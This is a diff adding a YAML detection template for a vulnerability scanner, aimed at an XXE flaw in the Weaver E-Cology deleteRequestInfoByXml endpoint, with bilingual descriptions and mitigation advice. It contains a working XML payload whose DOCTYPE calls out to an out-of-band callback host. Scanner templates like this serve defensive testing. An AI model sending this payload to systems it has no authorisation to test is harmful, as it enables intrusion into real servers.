@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0242
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /rest/ofs/deleteRequestInfoByXml
+    Headers: 'Content-Type: application/xml'
+    PostData: |-
+      <?xml version="1.0" encoding="utf-8"?>
+      <!DOCTYPE syscode SYSTEM "http://$oobDomain">
+      <M><syscode>&send;</syscode></M>
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ""
+    Logic: ""
+    OobWaitMs: 10000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-74
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - weaver
+Tags:
+  - xxe
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微E-Cology系统接口deleteRequestInfoByXml存在XXE漏洞
+    Description: |-
+      泛微e-cology是一款由泛微网络科技开发的协同管理平台，支持人力资源、财务、行政等多功能管理和移动办公。泛微e-cology系统接口`/rest/ofs/deleteRequestInfoByXml` 存在XXE漏洞
+      【判定依据（反连 OOB）】payload 里的反连域名已替换为引擎变量 `$oobDomain`，只要目标真的发起了外连，反连平台就会留下 DNS 命中——这是代码/命令真的执行了的硬证据，不需要回显。
+      【使用前提】任务里必须配置了反连平台；未配置时 `$oobDomain` 为空串，payload 里的域名会变成空域名（无害），本模版判否。
+      【原语料域名】语料使用占位域名（已替换）
+    Solution: 禁止把不可信输入交给代码/命令/表达式执行（反序列化、OGNL/SpEL、JNDI 等）；升级受影响组件；在出口侧限制服务器主动外连（可显著降低此类漏洞的可利用性）。
+    AffectedProducts: 指纹：app="泛微-协同商务系统"
+  en:
+    Name: Weaver E-Cology deleteRequestInfoByXml Interface XXE Vulnerability
+    Description: |-
+      Weaver e-cology is a collaborative management platform developed by Weaver Network Technology, supporting multi-functional management such as human resources, finance, and administration, as well as mobile office. The `/rest/ofs/deleteRequestInfoByXml` interface of the Weaver e-cology system has an XXE vulnerability.
+      [Judgment basis (OOB callback)] The callback domain in the payload has been replaced with the engine variable `$oobDomain`; as long as the target actually initiates an outbound connection, the callback platform will record a DNS hit — this is hard evidence that the code/command really executed, no response echo needed.
+      [Prerequisites] A callback platform must be configured in the task; when it is not configured, `$oobDomain` is an empty string, the domain in the payload becomes an empty domain (harmless), and this template reports negative.
+      [Original corpus domain] The corpus used a placeholder domain (already replaced).
+    Solution: Never pass untrusted input to code/command/expression execution (deserialization, OGNL/SpEL, JNDI, etc.); upgrade affected components; restrict server-initiated outbound connections on the egress side (this can significantly reduce the exploitability of such vulnerabilities).
+    AffectedProducts: 'Fingerprint: app="泛微-协同商务系统"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
